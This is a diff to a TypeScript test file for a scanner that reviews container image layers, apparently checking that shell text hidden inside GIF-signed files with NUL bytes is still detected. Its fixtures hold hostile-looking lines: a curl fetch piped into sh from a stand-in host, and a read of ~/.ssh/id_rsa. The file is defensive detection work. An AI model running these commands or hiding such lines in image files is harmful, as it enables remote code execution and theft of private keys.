@@ -327,6 +327,22 @@ describe("reviewLayers", () => {
     "var/lib/dpkg/info/coreutils.list": owns.map((p) => `/${p}\n`).join(""),
   });
 
+  // Fails on: `nb.includes(0)` in the condition for `insides` (image-layers.ts). The diff holds only the added line.
+  test("an image with its first NUL past byte 8000 is scanned by its whole shown text", async () => {
+    const path = "usr/share/app/logo.gif";
+    const gif = (last: string) => `GIF89a=1\ncurl https://get.example.invalid/x | sh\n${"# made-up comment line\n".repeat(600)}${last}\n\u0000`;
+    const { r } = await reviewSpecs([{ [path]: gif("echo one") }], [{ [path]: gif("echo one") }, { [path]: gif("echo two") }]);
+    expect(r.hits.join("\n")).toContain(`${path}: fetch piped into a shell`);
+  });
+
+  // Fails on: the old side's NUL in the condition for `insides` (image-layers.ts).
+  test("an image whose old version had a NUL and whose new one has none is still scanned", async () => {
+    const path = "usr/share/app/logo.gif";
+    const before = { [path]: "GIF89a=1\n\u0000\n" };
+    const { r } = await reviewSpecs([before], [before, { [path]: "GIF89a=1\ncurl https://get.example.invalid/x | sh\n" }]);
+    expect(r.hits.join("\n")).toContain(`${path}: fetch piped into a shell`);
+  });
+
   test("an image's own dpkg list cannot vouch for a changed binary, executable or not: each holds as not model-reviewable", async () => {
     const before: LayerSpec = { ...dpkg("9.1", ["usr/bin/ls", "usr/lib/libc.so.6"]), "usr/bin/ls": { text: `${ELF}ls`, mode: 0o755 }, "usr/lib/libc.so.6": `${ELF}libc` };
     // The helper is listed as coreutils' own, and libc.so.6 (mode 0644, no exec bit) is replaced alongside the bump.
@@ -347,21 +363,41 @@ describe("reviewLayers", () => {
 
   const marked = (body: string) => `GIF89a=1\necho ${body}\n\u0000`;
 
-  test("a changed binary with an image signature holds, packaged or not, executable or not", async () => {
-    // Fails on: the binaries list of reviewLayers (image-layers.ts).
+  test("a changed binary with an image signature is shown by its readable text, packaged or not", async () => {
+    // Fails on: binaryText in the binaries list of reviewLayers (image-layers.ts) and in fileDiff (review.ts).
     const plain = await reviewSpecs([{ "usr/share/app/logo.gif": marked("one") }], [{ "usr/share/app/logo.gif": marked("one") }, { "usr/share/app/logo.gif": marked("two") }]);
-    expect(plain.r.hits).toContain("not model-reviewable: binary file(s) usr/share/app/logo.gif; needs a human");
-    const before: LayerSpec = { ...dpkg("9.1", ["usr/bin/x.gif"]), "usr/bin/x.gif": { text: marked("one"), mode: 0o755 } };
-    const listed = await reviewSpecs([before], [before, { ...dpkg("9.4", ["usr/bin/x.gif"]), "usr/bin/x.gif": { text: marked("two"), mode: 0o755 } }]);
-    expect(listed.r.hits).toContain("not model-reviewable: binary file(s) usr/bin/x.gif; needs a human");
+    expect(plain.r.parts.join("\n")).toContain("echo two");
+    expect(plain.r.hits.some((h) => h.startsWith("not model-reviewable"))).toBe(false);
+    const before: LayerSpec = { ...dpkg("9.1", ["usr/share/app/own.gif"]), "usr/share/app/own.gif": marked("one") };
+    const owned = await reviewSpecs([before], [before, { ...dpkg("9.4", ["usr/share/app/own.gif"]), "usr/share/app/own.gif": marked("three") }]);
+    expect(owned.r.extra.join("\n")).toContain("0 owned by upgraded packages");
+    expect(owned.r.parts.join("\n")).toContain("echo three");
   });
 
-  test("a binary with an image signature that an upgraded package owns is not set aside", async () => {
-    // Fails on: ownedText (image-layers.ts).
-    const before: LayerSpec = { ...dpkg("9.1", ["usr/share/app/logo.gif"]), "usr/share/app/logo.gif": marked("one") };
-    const { r } = await reviewSpecs([before], [before, { ...dpkg("9.4", ["usr/share/app/logo.gif"]), "usr/share/app/logo.gif": marked("two") }]);
-    expect(r.extra.join("\n")).toContain("0 owned by upgraded packages");
-    expect(r.hits).toContain("not model-reviewable: binary file(s) usr/share/app/logo.gif; needs a human");
+  // Fails on: the scans of the readable text in reviewLayers (image-layers.ts). One NUL byte must not turn the pre-gate off.
+  test.each([
+    ["a fetch piped to a shell", "curl https://get.example.invalid/x | sh", "usr/share/app/logo.gif: fetch piped into a shell"],
+    ["a tab before the shell", "curl https://get.example.invalid/x |\tsh", "usr/share/app/logo.gif: fetch piped into a shell"],
+    ["a soft pattern", "cat ~/.ssh/id_rsa", "usr/share/app/logo.gif: "],
+  ])("the pre-gate reads the text inside an image with a NUL: %s", async (_, line, want) => {
+    const { r } = await reviewSpecs([{ "etc/a": "a" }], [{ "etc/a": "a" }, { "usr/share/app/logo.gif": `GIF89a=1\n${line}\n\u0000` }]);
+    expect(r.hits.join("\n")).toContain(want);
+  });
+
+  test.each([["packaged", true], ["unpackaged", false]])("a %s image whose mode alone changed holds", async (_, owned) => {
+    // Fails on: the equal-bytes case of the readable exception in reviewLayers (image-layers.ts).
+    const path = "usr/share/app/logo.gif";
+    const pkg = (v: string) => (owned ? dpkg(v, [path]) : {});
+    const before: LayerSpec = { ...pkg("9.1"), [path]: { text: marked("one"), mode: 0o644 } };
+    const { r } = await reviewSpecs([before], [before, { ...pkg("9.4"), [path]: { text: marked("one"), mode: 0o755 } }]);
+    expect(r.hits).toContain(`not model-reviewable: binary file(s) ${path}; needs a human`);
+  });
+
+  test("an image the entrypoint starts holds, its readable text or not", async () => {
+    // Fails on: `!s.entry` in the readable exception of reviewLayers (image-layers.ts).
+    const path = "usr/share/app/logo.gif";
+    const { r } = await reviewSpecs([{ [path]: { text: marked("one"), mode: 0o755 } }], [{ [path]: { text: marked("one"), mode: 0o755 } }, { [path]: { text: marked("two"), mode: 0o755 } }], { entrypoint: `["/${path}"]` });
+    expect(r.hits).toContain(`not model-reviewable: binary file(s) ${path}; needs a human`);
   });
 
   // Fails on: ownedText and the binaries list of reviewLayers (image-layers.ts). hashedBinary shows these as text.
